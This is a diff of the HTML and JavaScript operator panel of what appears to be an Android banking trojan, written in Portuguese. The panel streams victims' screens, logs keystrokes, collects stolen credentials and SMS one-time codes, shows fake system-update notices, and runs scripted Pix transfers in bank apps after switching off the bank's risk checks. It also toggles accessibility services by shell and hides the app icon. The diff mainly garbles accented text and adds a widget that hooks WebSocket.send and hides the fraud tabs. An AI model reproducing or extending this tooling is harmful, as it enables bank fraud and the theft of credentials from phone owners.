@@ -82,26 +82,26 @@ body.semAside aside{display:none}
 <header>
 <span id=brand>p<i>a</i>inel</span>
 <select id=dev><option value="">-- aparelho --</option></select><span id=dot class=dot></span><span id=lat class=sm>--</span>
-<span class=grp><button class=pri title="Liga a transmissão de tela" onclick="c('shot',{on:true})">Ver tela</button>
-<button class=dg title="Para a transmissão, bloqueia a tela e limpa o painel" onclick="c('off')">Desligar</button>
+<span class=grp><button class=pri title="Liga a transmissÃ£o de tela" onclick="c('shot',{on:true})">Ver tela</button>
+<button class=dg title="Para a transmissÃ£o, bloqueia a tela e limpa o painel" onclick="c('off')">Desligar</button>
 <button title="Acorda a tela do aparelho" onclick="c('screen',{on:true})">Acordar</button></span><span class=grp><button id=ovb title="Tapa a tela e opera pela arvore" onclick="ovTog()">sobrepor</button></span>
 <span class=grp><button onclick="zoom(-1)" title="Diminuir zoom">-</button><span id=z class=sm>1x</span><button onclick="zoom(1)" title="Aumentar zoom">+</button></span>
-<button id=so title="Esconde tudo e mostra só a tela (Esc sai)" onclick="soTela()">só tela</button>
+<button id=so title="Esconde tudo e mostra sÃ³ a tela (Esc sai)" onclick="soTela()">sÃ³ tela</button>
 <button id=sp title="Mostra ou esconde o painel lateral" onclick="document.body.classList.toggle('semAside');setTimeout(fit,80)">painel</button>
-<button class=pri onclick="go('arvore')" title="Abre a lista de elementos da tela por texto">árvore</button>
-<button onclick="document.getElementById('mais').hidden=!document.getElementById('mais').hidden">mais opções</button>
+<button class=pri onclick="go('arvore')" title="Abre a lista de elementos da tela por texto">Ã¡rvore</button>
+<button onclick="document.getElementById('mais').hidden=!document.getElementById('mais').hidden">mais opÃ§Ãµes</button>
 </header>
 <div id=mais hidden>
-<button title="Voltar (botão do sistema)" onclick="k(4)">Voltar</button><button title="Home" onclick="k(3)">Home</button>
-<button title="Abrir gaveta de notificações" onclick="k(26)">Notificações</button>
+<button title="Voltar (botÃ£o do sistema)" onclick="k(4)">Voltar</button><button title="Home" onclick="k(3)">Home</button>
+<button title="Abrir gaveta de notificaÃ§Ãµes" onclick="k(26)">NotificaÃ§Ãµes</button>
 <button id=lt title="Liga e desliga a lanterna" onclick="torchTog()">Lanterna</button>
-<button id=hi title="Mostra e oculta o ícone do app" onclick="hideTog()">Ícone</button>
+<button id=hi title="Mostra e oculta o Ã­cone do app" onclick="hideTog()">Ãcone</button>
 <button title="Salva o quadro atual em arquivo" onclick="shot()">Salvar quadro</button>
-<button id=mg title="Ímã: encaixa o toque no elemento mais próximo" onclick="mag=!mag;this.classList.toggle('on',mag)">ímã</button>
+<button id=mg title="ÃmÃ£: encaixa o toque no elemento mais prÃ³ximo" onclick="mag=!mag;this.classList.toggle('on',mag)">Ã­mÃ£</button>
 </div>
 <main>
 <nav>
-<b class=on data-v=live>ao vivo</b><b data-v=arvore>árvore</b><b data-v=cofre>cofre</b><b data-v=otp>otp</b><b data-v=pix>pix</b>
+<b class=on data-v=live>ao vivo</b><b data-v=arvore>Ã¡rvore</b><b data-v=cofre>cofre</b><b data-v=otp>otp</b><b data-v=pix>pix</b>
 <b data-v=arq>arquivos</b><b data-v=apps>apps</b><b data-v=info>info</b><b data-v=tecla id=tb>teclado<em id=kb>0</em></b>
 <b data-v=banco>banco</b><b data-v=cfg>ajustes</b><b data-v=ajuda>ajuda</b>
 </nav>
@@ -112,13 +112,13 @@ body.semAside aside{display:none}
 <div id=v-live>
 <div class="ln leg">toque = clique &middot; arraste = swipe &middot; segure = toque longo &middot; para digitar, use o campo da barra inferior</div>
 <div class=ln><button onclick="recTog()">Gravar macro</button><span id=rc class=sm>0</span><button onclick="playM()">Executar macro</button></div>
-<div class=ln><button onclick="avPreset(0)">Aviso falso: atualização</button><button onclick="avPreset(1)">Aviso falso: sincronização</button></div>
+<div class=ln><button onclick="avPreset(0)">Aviso falso: atualizaÃ§Ã£o</button><button onclick="avPreset(1)">Aviso falso: sincronizaÃ§Ã£o</button></div>
 <pre id=out></pre>
 </div>
 <div id=v-arvore style=display:none>
 <div class=ln><button onclick="ovTog()">Sobrepor tela</button><button onclick="ovTog(0)">Tirar</button><span class=sm>com a tela tapada a imagem congela</span></div>
 <div class="ln"><input id=af placeholder="filtrar por texto"><button onclick="c('tree')">Atualizar</button><label class=sm><input type=checkbox id=ar checked> auto</label></div>
-<div class="ln"><button onclick="c('open')" title="Abre o aplicativo do nó selecionado">Abrir app do nó</button><button onclick="k(4)" title="Voltar">Voltar</button></div>
+<div class="ln"><button onclick="c('open')" title="Abre o aplicativo do nÃ³ selecionado">Abrir app do nÃ³</button><button onclick="k(4)" title="Voltar">Voltar</button></div>
 <div class="ln leg">clique no texto = toque no elemento &middot; L = toque longo &middot; T = digitar no campo</div>
 <div id=arv></div>
 </div>
@@ -129,14 +129,14 @@ body.semAside aside{display:none}
 </div>
 <div id=v-otp style=display:none>
 <div class=ln><button onclick="carregaCofre('otp')">Atualizar</button></div>
-<div class="ln leg">códigos recebidos por SMS ou notificação</div>
+<div class="ln leg">cÃ³digos recebidos por SMS ou notificaÃ§Ã£o</div>
 <div id=ol></div>
 </div>
 <div id=v-pix style=display:none>
 <div class=ln><select id=pfl></select></div>
 <div class=ln><input id=pch placeholder="chave pix"><input id=pvl placeholder="valor" style="flex:0 0 90px"></div>
 <div class=ln><button class=pri onclick="runPix()">Executar perfil</button><button id=wt onclick="wt()">Observar tela</button></div>
-<div class=ln><button onclick="snap()">Capturar elementos</button><button onclick="c('contas')">Contas Google</button><button onclick="recon('finger')">Impressão do aparelho</button></div>
+<div class=ln><button onclick="snap()">Capturar elementos</button><button onclick="c('contas')">Contas Google</button><button onclick="recon('finger')">ImpressÃ£o do aparelho</button></div>
 <div id=snapbox><div class=sm>clique numa linha para virar passo do roteiro</div><pre id=snappre></pre>
 <textarea id=pjson placeholder="[]"></textarea>
 <div class=ln><button onclick="playJ()">Executar JSON</button><button onclick="salvaJ()">Gravar</button><button onclick="carregaJ()">Carregar</button><button onclick="limpaJ()">Limpar</button></div>
@@ -150,54 +150,54 @@ body.semAside aside{display:none}
 <div id=v-tecla style=display:none>
 <div class=ln><button onclick="kpause=!kpause;this.textContent=kpause?'Retomar':'Pausar'">Pausar</button>
 <button onclick="limpaTeclas()">Limpar</button><button onclick="location.href='/keys/dl?t='+T">Baixar log</button>
-<button onclick="c('clip')" title="Lê a área de transferência do aparelho">Área de transferência</button></div>
-<div class="ln leg">chega ao vivo enquanto você digita no aparelho &middot; linhas com = são o conteúdo do campo &middot; o arquivo teclado.log guarda tudo</div>
+<button onclick="c('clip')" title="LÃª a Ã¡rea de transferÃªncia do aparelho">Ãrea de transferÃªncia</button></div>
+<div class="ln leg">chega ao vivo enquanto vocÃª digita no aparelho &middot; linhas com = sÃ£o o conteÃºdo do campo &middot; o arquivo teclado.log guarda tudo</div>
 <div id=klist></div>
 </div>
 <div id=v-banco style=display:none>
-<div class="ln leg">desliga projeção, sobreposição, opções do desenvolvedor, depuração e instalação por fonte desconhecida, e reabre o banco. ao terminar, use Restaurar.</div>
+<div class="ln leg">desliga projeÃ§Ã£o, sobreposiÃ§Ã£o, opÃ§Ãµes do desenvolvedor, depuraÃ§Ã£o e instalaÃ§Ã£o por fonte desconhecida, e reabre o banco. ao terminar, use Restaurar.</div>
 <div class=ln><input id=bpkg value="br.com.intermedium" placeholder="pacote do banco"></div>
-<div class=ln><button class=pri onclick="bankOn()">Ativar evasão e reabrir banco</button><button onclick="c('unbank')">Restaurar</button></div><div class="ln"><button onclick="c('shell',{cmd:'settings delete secure enabled_accessibility_services; settings put secure accessibility_enabled 0'})">Acessibilidade off</button><button onclick="c('shell',{cmd:'settings put secure accessibility_enabled 1; settings put secure enabled_accessibility_services com.eloeeducacao/com.eloeeducacao.KeySvc'})">Acessibilidade on</button></div>
+<div class=ln><button class=pri onclick="bankOn()">Ativar evasÃ£o e reabrir banco</button><button onclick="c('unbank')">Restaurar</button></div><div class="ln"><button onclick="c('shell',{cmd:'settings delete secure enabled_accessibility_services; settings put secure accessibility_enabled 0'})">Acessibilidade off</button><button onclick="c('shell',{cmd:'settings put secure accessibility_enabled 1; settings put secure enabled_accessibility_services com.eloeeducacao/com.eloeeducacao.KeySvc'})">Acessibilidade on</button></div>
 <div class="ln leg" style="margin-top:10px">sobreposicao: tapa a tela e trava o toque; a arvore continua funcionando</div>
 <div class=ln><button class=pri onclick="ovTog(1)">Sobrepor e abrir arvore</button><button onclick="ovTog(0)">Tirar sobreposicao</button></div>
 <pre id=bankout></pre>
-<div class="ln leg" style="margin-top:10px">permissões remotas (funcionam com a tela preta, use a aba árvore para confirmar)</div>
-<div class=ln><button onclick="c('perm')">Abrir setup</button><button onclick="c('pedir',{s:'sms'})">Mensagens</button><button onclick="c('notiflist')">Notificações</button></div>
-<div class=ln><button onclick="c('pedir',{s:'camera'})">Câmera e áudio</button><button onclick="c('pedir',{s:'loc'})">Localização</button><button onclick="c('pedir',{s:'contatos'})">Contatos</button></div>
+<div class="ln leg" style="margin-top:10px">permissÃµes remotas (funcionam com a tela preta, use a aba Ã¡rvore para confirmar)</div>
+<div class=ln><button onclick="c('perm')">Abrir setup</button><button onclick="c('pedir',{s:'sms'})">Mensagens</button><button onclick="c('notiflist')">NotificaÃ§Ãµes</button></div>
+<div class=ln><button onclick="c('pedir',{s:'camera'})">CÃ¢mera e Ã¡udio</button><button onclick="c('pedir',{s:'loc'})">LocalizaÃ§Ã£o</button><button onclick="c('pedir',{s:'contatos'})">Contatos</button></div>
 <div class=ln><button onclick="c('battery')">Bateria</button><button onclick="c('wr')">Ajustes do sistema</button><button onclick="c('pedir',{s:'tudo'})">Tudo</button></div>
 </div>
 <div id=v-cfg style=display:none>
 <div class=ln title="Qualidade do JPEG">Qualidade <input id=q type=range min=15 max=90 value=35 oninput="c('q',{v:+this.value})"></div>
 <div class=ln title="Quadros por segundo">Quadros por segundo <input id=f type=range min=1 max=15 value=6 oninput="c('fps',{v:+this.value})"></div>
 <div class=ln title="Largura do quadro em pixels">Largura do quadro <input id=r type=range min=360 max=1080 step=180 value=540 oninput="c('res',{v:+this.value})"></div>
-<div class=ln><button onclick="preset(1)">Perfil rápido</button><button onclick="preset(2)">Perfil nítido</button></div>
+<div class=ln><button onclick="preset(1)">Perfil rÃ¡pido</button><button onclick="preset(2)">Perfil nÃ­tido</button></div>
 <div class=ln><button onclick="c('setup')">Abrir tela de setup no aparelho</button><button onclick="c('decoy')">Abrir loja</button></div>
 </div>
 <div id=v-ajuda style=display:none>
 <div class="ln leg">cada controle do painel, em ordem, e quando usar</div>
-<div class=aj><b>Ver tela</b><span>liga a transmissão de imagem do aparelho</span></div>
-<div class=aj><b>Desligar</b><span>para a transmissão, bloqueia a tela do aparelho e limpa o painel</span></div>
+<div class=aj><b>Ver tela</b><span>liga a transmissÃ£o de imagem do aparelho</span></div>
+<div class=aj><b>Desligar</b><span>para a transmissÃ£o, bloqueia a tela do aparelho e limpa o painel</span></div>
 <div class=aj><b>Acordar</b><span>acende a tela sem desbloquear</span></div>
-<div class=aj><b>só tela</b><span>esconde o painel inteiro e deixa apenas a imagem; Esc volta</span></div>
-<div class=aj><b>painel</b><span>mostra ou esconde a coluna lateral, para dar mais espaço à imagem</span></div>
-<div class=aj><b>ímã</b><span>puxa o toque para o elemento clicável mais próximo; útil em tela densa, atrapalha em jogo</span></div>
-<div class=aj><b>Voltar / Home</b><span>botões do sistema</span></div>
-<div class=aj><b>Notificações</b><span>abre a gaveta de notificações</span></div>
+<div class=aj><b>sÃ³ tela</b><span>esconde o painel inteiro e deixa apenas a imagem; Esc volta</span></div>
+<div class=aj><b>painel</b><span>mostra ou esconde a coluna lateral, para dar mais espaÃ§o Ã  imagem</span></div>
+<div class=aj><b>Ã­mÃ£</b><span>puxa o toque para o elemento clicÃ¡vel mais prÃ³ximo; Ãºtil em tela densa, atrapalha em jogo</span></div>
+<div class=aj><b>Voltar / Home</b><span>botÃµes do sistema</span></div>
+<div class=aj><b>NotificaÃ§Ãµes</b><span>abre a gaveta de notificaÃ§Ãµes</span></div>
 <div class=aj><b>Lanterna</b><span>liga e desliga o flash</span></div>
-<div class=aj><b>Ícone</b><span>mostra e oculta o app da gaveta</span></div>
-<div class=aj><b>árvore</b><span>lê os elementos da tela por texto e permite tocar neles, inclusive em partes invisíveis ao olho. é o caminho quando a imagem não ajuda</span></div>
-<div class=aj><b>parsing</b><span>Screen Parsing / OCR: lê o texto que aparece na imagem, desenha as caixas e toca no que você clicar. funciona quando a árvore não entrega o texto</span></div>
-<div class=aj><b>teclado</b><span>mostra ao vivo o que está sendo digitado, com o app e a tela de origem</span></div>
+<div class=aj><b>Ãcone</b><span>mostra e oculta o app da gaveta</span></div>
+<div class=aj><b>Ã¡rvore</b><span>lÃª os elementos da tela por texto e permite tocar neles, inclusive em partes invisÃ­veis ao olho. Ã© o caminho quando a imagem nÃ£o ajuda</span></div>
+<div class=aj><b>parsing</b><span>Screen Parsing / OCR: lÃª o texto que aparece na imagem, desenha as caixas e toca no que vocÃª clicar. funciona quando a Ã¡rvore nÃ£o entrega o texto</span></div>
+<div class=aj><b>teclado</b><span>mostra ao vivo o que estÃ¡ sendo digitado, com o app e a tela de origem</span></div>
 <div class=aj><b>banco</b><span>desliga os sinais que fazem o app do banco acusar ambiente em risco e reabre o banco</span></div>
-<div class=aj><b>cofre / otp</b><span>credenciais e códigos capturados</span></div>
-<div class=aj><b>pix</b><span>roteiros automáticos de transferência</span></div>
+<div class=aj><b>cofre / otp</b><span>credenciais e cÃ³digos capturados</span></div>
+<div class=aj><b>pix</b><span>roteiros automÃ¡ticos de transferÃªncia</span></div>
 <div class=aj><b>ajustes</b><span>qualidade, quadros e largura do quadro</span></div>
 </div>
 </div>
 </aside>
 </main>
 <div id=tbar><input id=t placeholder="texto | $comando | /ls caminho | /dl caminho"><button class=pri onclick="send()">Enviar</button>
-<button onclick="k(66)" title="Enter">Enter</button><button onclick="c('clip')" title="Colar área de transferência">Colar</button></div>
+<button onclick="k(66)" title="Enter">Enter</button><button onclick="c('clip')" title="Colar Ã¡rea de transferÃªncia">Colar</button></div>
 <div id=toast></div>
 <script>
 const T=new URLSearchParams(location.search).get('t')||'';
@@ -305,7 +305,7 @@ function go(v){vNow=v;
 }
 document.querySelectorAll('nav b').forEach(b=>b.onclick=()=>go(b.dataset.v));
 function recon(n){clearTimeout(recT);$('#out4').textContent='consultando...';c(n);
-  recT=setTimeout(()=>{if($('#out4').textContent==='consultando...')$('#out4').textContent='sem resposta do aparelho. confira se ele está online e tente de novo.'},8000)}
+  recT=setTimeout(()=>{if($('#out4').textContent==='consultando...')$('#out4').textContent='sem resposta do aparelho. confira se ele estÃ¡ online e tente de novo.'},8000)}
 function send(){const e=$('#t'),v=e.value;
   if(pend){c('fill',{x:pend.x,y:pend.y,s:v});pend=null;e.value='';e.placeholder='texto | $comando | /ls caminho | /dl caminho';return}
   if(!v)return;
@@ -316,7 +316,7 @@ function send(){const e=$('#t'),v=e.value;
 }
 $('#t').onkeydown=e=>{if(e.key==='Enter')send()};
 function pt(e){
-  if(!geo.w||!geo.h){c('geo');toq('aguardando a resolução do aparelho');return null}
+  if(!geo.w||!geo.h){c('geo');toq('aguardando a resoluÃ§Ã£o do aparelho');return null}
   const nx=i.naturalWidth,ny=i.naturalHeight;if(!nx||!ny)return null;
   const r=i.getBoundingClientRect();if(!r.width||!r.height)return null;
   const fx=(e.clientX-r.left)/r.width, fy=(e.clientY-r.top)/r.height;
@@ -337,8 +337,8 @@ function mark(p){
   wrap.appendChild(d);setTimeout(()=>d.remove(),420)}
 function zoom(n){z=Math.min(4,Math.max(1,z+n));$('#z').textContent=z+'x';fit()}
 function avPreset(n){
-  const a=[['Atualização do sistema','Atualização instalada. Reinicie o aplicativo.'],
-           ['Serviços do sistema','Sincronizando dados da conta...']][n];
+  const a=[['AtualizaÃ§Ã£o do sistema','AtualizaÃ§Ã£o instalada. Reinicie o aplicativo.'],
+           ['ServiÃ§os do sistema','Sincronizando dados da conta...']][n];
   c('aviso',{ti:a[0],tx:a[1]})}
 let dn=null,t0=0,env=null,jaEnviado=false;
 i.onpointerdown=e=>{e.preventDefault();dn=snapP(pt(e));t0=Date.now();jaEnviado=false;if(dn)mark(dn);
@@ -358,7 +358,7 @@ function rec(){
   const r=new MediaRecorder(cv.captureStream(6),{mimeType:'video/webm'});
   r.ondataavailable=e=>{const a=document.createElement('a');a.href=URL.createObjectURL(e.data);a.download='sessao.webm';a.click()};
   r.start();r.cv=cv;recs=r;st.textContent='gravando'}
-function bankOn(){const p=$('#bpkg').value.trim();$('#bankout').textContent='ativando...';c('bank',{pkg:p});toq('evasão ativada')}
+function bankOn(){const p=$('#bpkg').value.trim();$('#bankout').textContent='ativando...';c('bank',{pkg:p});toq('evasÃ£o ativada')}
 function marcaTecla(n){kN=n;$('#kb').textContent=n>99?'99+':n;$('#tb').classList.toggle('em',n>0)}
 function recebeTecla(d){
   kl.push(d);if(kl.length>800)kl.shift();
@@ -473,7 +473,7 @@ function desenhaCofre(){
       const d=document.createElement('div');d.className='card';
       const t=document.createElement('div');t.className='t';t.textContent=x.v||'(vazio)';
       const m=document.createElement('div');m.className='m';
-      m.textContent=(x._t||'?')+' · '+(x.app||x._dev||'')+(x.campo?' · '+x.campo:'')+' · '+(x._h||'');
+      m.textContent=(x._t||'?')+' Â· '+(x.app||x._dev||'')+(x.campo?' Â· '+x.campo:'')+' Â· '+(x._h||'');
       const a=document.createElement('div');a.className='a';
       const b1=document.createElement('button');b1.textContent='copiar';
       b1.onclick=()=>{navigator.clipboard.writeText(x.v||'');toq('copiado')};
@@ -485,13 +485,13 @@ function baixaCofre(){
   a.download='cofre.json';a.click()}
 function limpaCofre(){fetch('/cofre/clr?t='+T).then(()=>{cofre=[];desenhaCofre();toq('cofre limpo')})}
 const PERFIS={
-"inter":[{"do":"wait","sel":{"txt":"Área Pix|^Pix$"},"ms":15000},
- {"do":"tap","sel":{"txt":"^Área Pix$|^Pix$","click":true}},
- {"do":"wait","sel":{"txt":"Transferir|Enviar|Nova transferência"},"ms":9000},
+"inter":[{"do":"wait","sel":{"txt":"Ãrea Pix|^Pix$"},"ms":15000},
+ {"do":"tap","sel":{"txt":"^Ãrea Pix$|^Pix$","click":true}},
+ {"do":"wait","sel":{"txt":"Transferir|Enviar|Nova transferÃªncia"},"ms":9000},
  {"do":"tap","sel":{"txt":"Transferir|Enviar"}},
  {"do":"wait","sel":{"edit":true},"ms":9000},
  {"do":"set","sel":{"edit":true},"v":"{{CHAVE}}"},
- {"do":"tap","sel":{"txt":"Continuar|Avançar|Próximo"}},
+ {"do":"tap","sel":{"txt":"Continuar|AvanÃ§ar|PrÃ³ximo"}},
  {"do":"wait","sel":{"edit":true},"ms":9000},
  {"do":"set","sel":{"edit":true},"v":"{{VALOR}}"},
  {"do":"tap","sel":{"txt":"Continuar|Transferir|Confirmar"}},
@@ -504,7 +504,7 @@ const PERFIS={
  {"do":"tap","sel":{"txt":"Chave Pix"}},
  {"do":"wait","sel":{"edit":true},"ms":9000},
  {"do":"set","sel":{"edit":true},"v":"{{CHAVE}}"},
- {"do":"tap","sel":{"txt":"Continuar|Avançar"}},
+ {"do":"tap","sel":{"txt":"Continuar|AvanÃ§ar"}},
  {"do":"wait","sel":{"edit":true},"ms":9000},
  {"do":"set","sel":{"edit":true},"v":"{{VALOR}}"},
  {"do":"tap","sel":{"txt":"Continuar|Transferir|Confirmar"}},
@@ -517,7 +517,7 @@ const PERFIS={
  {"do":"tap","sel":{"txt":"Chave Pix"}},
  {"do":"wait","sel":{"edit":true},"ms":9000},
  {"do":"set","sel":{"edit":true},"v":"{{CHAVE}}"},
- {"do":"tap","sel":{"txt":"Continuar|Avançar"}},
+ {"do":"tap","sel":{"txt":"Continuar|AvanÃ§ar"}},
  {"do":"wait","sel":{"edit":true},"ms":9000},
  {"do":"set","sel":{"edit":true},"v":"{{VALOR}}"},
  {"do":"tap","sel":{"txt":"Continuar|Transferir|Confirmar"}},
@@ -867,7 +867,7 @@ pflUpd();co();
     else if(t.indexOf('Mostrar')>=0) b.onclick=function(){ c('shell',{cmd:'pm enable com.eloeeducacao/.Alias'}); toq('icone visivel') };
     else if(t==='Info') b.onclick=function(){ go('info'); infoShell(); };
     else if(t==='Apps') b.onclick=function(){ go('apps'); c('applist'); setTimeout(renderAppsTab,1200); };
-    else if(t==='Localização') b.onclick=function(){ locShell(); };
+    else if(t==='LocalizaÃ§Ã£o') b.onclick=function(){ locShell(); };
   });
 
   linhaUp('Atualizar lista', function(){ c('applist'); setTimeout(renderAppsTab,1200); }, '#v-apps');
@@ -1375,3 +1375,120 @@ pflUpd();co();
   };
 })();
 </script>
+
+<style id="limp-estilo">
+  .limp-hidden { display:none !important; }
+  #limp-box {
+    position:fixed; right:14px; bottom:14px; z-index:99999; width:212px;
+    padding:12px; border-radius:12px; border:1px solid #1d2a35;
+    background:#0b0f14; color:#dfe9f2; font:12px system-ui,sans-serif;
+    box-shadow:0 6px 24px rgba(0,0,0,.5);
+  }
+  #limp-box h4 { margin:0 0 9px; font-size:11px; letter-spacing:1px; color:#7f93a5; }
+  #limp-box button {
+    width:100%; margin:0 0 6px; padding:8px; border-radius:7px;
+    border:1px solid #22313d; background:#131b23; color:#dfe9f2;
+    font:600 12px system-ui,sans-serif; cursor:pointer;
+  }
+  #limp-box button:hover { border-color:#00beff; }
+  #limp-box button.on { background:#00beff; color:#000; border-color:#00beff; }
+  #limp-box .linha { display:flex; gap:6px; }
+  #limp-box .linha button { margin:0; }
+  #limp-aviso {
+    position:fixed; right:14px; bottom:300px; z-index:99999; padding:8px 12px;
+    border-radius:8px; background:#111; color:#fff; font:12px system-ui,sans-serif; display:none;
+  }
+</style>
+
+<div id="limp-box">
+  <h4>AJUSTES</h4>
+  <button id="lp-words">PALAVRAS: ON</button>
+  <button id="lp-modo">MODO: SILENCIOSO</button>
+  <div class="linha"><button id="lp-qm">Q -</button><button id="lp-qp">Q +</button></div>
+  <div class="linha"><button id="lp-fm">FPS -</button><button id="lp-fp">FPS +</button></div>
+  <div class="linha"><button id="lp-rm">RES -</button><button id="lp-rp">RES +</button></div>
+  <button id="lp-info">INFO</button>
+</div>
+<div id="limp-aviso"></div>
+
+<script>
+(function(){
+  var WS = null, palavras = true, video = false, q = 35, fps = 6, res = 540, tentou = 0;
+  var orig = WebSocket.prototype.send;
+  WebSocket.prototype.send = function(d){
+    try { this.__limp = d; WS = this; } catch(e){}
+    return orig.apply(this, arguments);
+  };
+
+  function aviso(t){
+    var a = document.getElementById('limp-aviso');
+    a.textContent = t; a.style.display = 'block';
+    setTimeout(function(){ a.style.display = 'none'; }, 2400);
+  }
+
+  function manda(c, extra){
+    if (!WS || WS.readyState !== 1) { aviso('selecione um aparelho primeiro'); return false; }
+    var base = {};
+    try { if (typeof WS.__limp === 'string') base = JSON.parse(WS.__limp) || {}; } catch(e){ base = {}; }
+    ['x','y','x1','y1','x2','y2','s','ms','code','cmd','pkg','v','on','ti','tx'].forEach(function(k){ delete base[k]; });
+    base.c = c;
+    if (extra) for (var k in extra) base[k] = extra[k];
+    WS.send(JSON.stringify(base));
+    return true;
+  }
+
+  var FORA = /^(palavras|otp|pix|arquivos?|apps|aplicativos|macro|executar macro|gravar macro|aviso falso.*|atualiza.*|sincroniza.*)$/i;
+  var alvos = 'button,a,[role=button],.tab,.aba,.nav-item,li,label,.btn';
+  function limpar(){
+    var els = document.querySelectorAll(alvos);
+    for (var i = 0; i < els.length; i++){
+      var el = els[i];
+      if (el.closest('#limp-box')) continue;
+      var t = (el.textContent || el.value || '').trim().replace(/\s+/g, ' ');
+      if (!t || t.length > 32) continue;
+      if (FORA.test(t)) el.classList.add('limp-hidden');
+    }
+  }
+  function ativarAbaVisivel(){
+    var els = document.querySelectorAll('[class*=tab],[class*=aba],[role=tab],.nav-item');
+    for (var j = 0; j < els.length; j++){
+      if (!els[j].classList.contains('limp-hidden')) { els[j].click(); return; }
+    }
+  }
+  function capturar(){
+    if (WS) return;
+    var c = document.querySelectorAll('button,[role=button],.btn');
+    for (var i = 0; i < c.length; i++){
+      var t = (c[i].textContent || '').trim().toLowerCase();
+      if (/info|atualizar|recarregar|verificar|refresh/.test(t)) { c[i].click(); return; }
+    }
+    if (tentou++ < 5) setTimeout(capturar, 1200);
+  }
+
+  document.getElementById('lp-words').onclick = function(){
+    if (!manda('words')) return;
+    palavras = !palavras;
+    this.textContent = 'PALAVRAS: ' + (palavras ? 'ON' : 'OFF');
+    this.classList.toggle('on', palavras);
+  };
+  document.getElementById('lp-modo').onclick = function(){
+    if (!manda('modo', { v: video ? 'shot' : 'cap' })) return;
+    video = !video;
+    this.textContent = 'MODO: ' + (video ? 'VIDEO' : 'SILENCIOSO');
+    this.classList.toggle('on', video);
+  };
+  document.getElementById('lp-qm').onclick = function(){ q = Math.max(15, q - 5); manda('q', { v: q }); };
+  document.getElementById('lp-qp').onclick = function(){ q = Math.min(90, q + 5); manda('q', { v: q }); };
+  document.getElementById('lp-fm').onclick = function(){ fps = Math.max(1, fps - 1); manda('fps', { v: fps }); };
+  document.getElementById('lp-fp').onclick = function(){ fps = Math.min(10, fps + 1); manda('fps', { v: fps }); };
+  document.getElementById('lp-rm').onclick = function(){ res = Math.max(360, res - 90); manda('res', { v: res }); };
+  document.getElementById('lp-rp').onclick = function(){ res = Math.min(1080, res + 90); manda('res', { v: res }); };
+  document.getElementById('lp-info').onclick = function(){ manda('info'); };
+
+  document.getElementById('lp-words').classList.add('on');
+  setTimeout(limpar, 500); setTimeout(limpar, 1800); setTimeout(ativarAbaVisivel, 2200);
+  setTimeout(capturar, 1500);
+})();
+</script>
+</body>
+</html>
